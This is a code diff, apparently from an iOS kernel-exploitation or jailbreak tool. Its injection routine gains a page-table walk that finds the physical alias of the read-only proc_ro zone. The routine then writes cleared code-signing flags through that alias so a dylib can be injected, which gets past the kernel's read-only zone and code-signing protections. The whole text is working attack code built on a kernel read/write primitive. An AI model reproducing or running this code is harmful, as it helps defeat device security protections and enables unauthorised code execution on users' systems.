@@ -9957,6 +9957,9 @@ static BOOL RCDuoInjectDylibBody(
     BOOL csflagsPatched = NO;
     uint64_t ro = 0, rawRo = 0;
     uint64_t originalQword = 0, readbackQword = 0;
+    uint64_t csflagsPA = 0, csflagsAlias = 0, apertureOffset = 0;
+    uint64_t physMapBase = 0, physMapEnd = 0, firstPhys = 0;
+    uint64_t rootTableVA = 0, walkTableVA = 0, leafEntry = 0;
     uint32_t originalFlags = 0, patchedFlags = 0;
     int32_t fileFd = -1, sockFd = -1;
     uint64_t getenvFn = 0, strcpyFn = 0, strcatFn = 0, mallocFn = 0;
@@ -10204,6 +10207,121 @@ static BOOL RCDuoInjectDylibBody(
         readOK = RCRead64(ro + 0x20, &originalQword,
                           &operationError, @"inject csflags qword");
     }
+    /* proc_ro is allocated from the ZC_READONLY proc_ro zone.  A direct
+     * kernel store to it faults/panics.  Resolve its physical page through
+     * the task's page tables and use the SPTM physical aperture alias, which
+     * is the writable path the kernel itself uses (pmap_ro_zone_memcpy). */
+    if (readOK) {
+        KRWInfo info = krw_info();
+        uint64_t lowGlo = UINT64_C(0xfffffff00b2e0000) + info.kernelSlide;
+        uint64_t magic = 0, rawTask = 0, rawMap = 0, rawPmap = 0;
+        uint64_t rawRoot = 0, rawRootPA = 0;
+        const uint64_t pageMask = UINT64_C(0x3fff);
+        const uint64_t tableMask = UINT64_C(0x0000ffffffffc000);
+        readOK = RCRead64(lowGlo + 0x80, &magic, &operationError,
+                          @"inject lowGlo magic") &&
+            RCRead64(lowGlo + 0xd0, &firstPhys, &operationError,
+                     @"inject lowGlo first physical") &&
+            RCRead64(lowGlo + 0xe0, &physMapBase, &operationError,
+                     @"inject lowGlo physmap base") &&
+            RCRead64(lowGlo + 0xe8, &physMapEnd, &operationError,
+                     @"inject lowGlo physmap end") &&
+            RCRead64(ro + 0x8, &rawTask, &operationError,
+                     @"inject pr_task");
+        if (readOK &&
+            (magic != UINT64_C(0xC0DEC0DE) || !firstPhys || !physMapBase ||
+             physMapEnd <= physMapBase || firstPhys >= physMapBase)) {
+            readOK = NO;
+            operationError = RCError(221,
+                @"lowGlo physical-aperture metadata was invalid");
+        }
+        if (readOK) {
+            apertureOffset = physMapBase - firstPhys;
+            uint64_t task = RCPointerForAccess(rawTask);
+            readOK = RCIsKernelPointer(task) &&
+                RCRead64(task + o->task_map, &rawMap, &operationError,
+                         @"inject task map");
+        }
+        if (readOK) {
+            uint64_t map = RCPointerForAccess(rawMap);
+            readOK = RCIsKernelPointer(map) &&
+                RCRead64(map + o->vm_map_pmap, &rawPmap, &operationError,
+                         @"inject vm_map pmap");
+        }
+        if (readOK) {
+            uint64_t pmap = RCPointerForAccess(rawPmap);
+            readOK = RCIsKernelPointer(pmap) &&
+                RCRead64(pmap + o->pmap_tte, &rawRoot, &operationError,
+                         @"inject pmap root") &&
+                RCRead64(pmap + o->pmap_ttep, &rawRootPA, &operationError,
+                         @"inject pmap root physical");
+            if (readOK) {
+                rootTableVA = RCPointerForAccess(rawRoot);
+                if (!RCIsKernelPointer(rootTableVA) ||
+                    (rootTableVA & pageMask) != (rawRootPA & pageMask)) {
+                    readOK = NO;
+                    operationError = RCError(221,
+                        @"pmap root physical-aperture offset mismatch");
+                }
+            }
+        }
+        if (readOK) {
+            const unsigned shifts[3] = {36, 25, 14};
+            uint64_t va = ro + 0x20;
+            walkTableVA = rootTableVA;
+            for (unsigned level = 0; level < 3 && readOK; ++level) {
+                uint64_t index = (va >> shifts[level]) & 0x7ff;
+                readOK = RCRead64(walkTableVA + index * 8, &leafEntry,
+                                  &operationError,
+                                  @"inject page-table entry");
+                if (!readOK) break;
+                if ((leafEntry & 3) != 3) {
+                    readOK = NO;
+                    operationError = RCError(221,
+                        @"proc_ro page-table entry was not a leaf/table");
+                    break;
+                }
+                if (level < 2) {
+                    uint64_t childPA = leafEntry & tableMask;
+                    walkTableVA = childPA + apertureOffset;
+                    if (!childPA || walkTableVA < physMapBase ||
+                        walkTableVA >= physMapEnd) {
+                        readOK = NO;
+                        operationError = RCError(221,
+                            @"proc_ro child page table was outside physmap");
+                        break;
+                    }
+                } else {
+                    uint64_t pagePA = leafEntry & tableMask;
+                    csflagsPA = pagePA | (va & pageMask);
+                    csflagsAlias = csflagsPA + apertureOffset;
+                    if (!pagePA || csflagsAlias < physMapBase ||
+                        csflagsAlias >= physMapEnd) {
+                        readOK = NO;
+                        operationError = RCError(221,
+                            @"proc_ro physical alias was outside physmap");
+                        break;
+                    }
+                }
+            }
+        }
+        if (readOK) {
+            uint64_t aliasQword = 0;
+            readOK = RCRead64(csflagsAlias, &aliasQword, &operationError,
+                              @"inject csflags alias read") &&
+                aliasQword == originalQword;
+            if (!readOK && !operationError) {
+                operationError = RCError(221,
+                    @"proc_ro physical alias did not match expected value");
+            }
+            if (readOK) {
+                RCLog(logger,
+                      @"RC DUO INJECT csflags_alias ro=0x%016llx pa=0x%016llx alias=0x%016llx aperture=0x%016llx range=0x%016llx-0x%016llx",
+                      ro, csflagsPA, csflagsAlias, apertureOffset,
+                      physMapBase, physMapEnd);
+            }
+        }
+    }
     sessionEnded = RCReadSessionEnd(&sessionError,
                                     @"inject csflags read");
     if (!sessionEnded && !operationError) operationError = sessionError;
@@ -10220,7 +10338,7 @@ static BOOL RCDuoInjectDylibBody(
     if (patchedFlags != originalFlags) {
         uint64_t patchedQword = (originalQword & UINT64_C(0xffffffff)) |
             ((uint64_t)patchedFlags << 32);
-        if (!RCWrite64(ro + 0x20, patchedQword, &operationError,
+        if (!RCWrite64(csflagsAlias, patchedQword, &operationError,
                        @"inject csflags clear") ||
             !RCQuiesceTransport(180000, logger, &operationError,
                                 @"inject-csflags-clear")) {
@@ -10323,9 +10441,9 @@ cleanup:
     }
     if (csflagsPatched) {
         NSError *restoreError = nil;
-        BOOL restored = RCWrite64(ro + 0x20, originalQword,
-                                  &restoreError,
-                                  @"inject csflags restore");
+        BOOL restored = csflagsAlias &&
+            RCWrite64(csflagsAlias, originalQword,
+                      &restoreError, @"inject csflags restore");
         if (restored &&
             RCQuiesceTransport(180000, logger, &restoreError,
                                @"inject-csflags-restore")) {
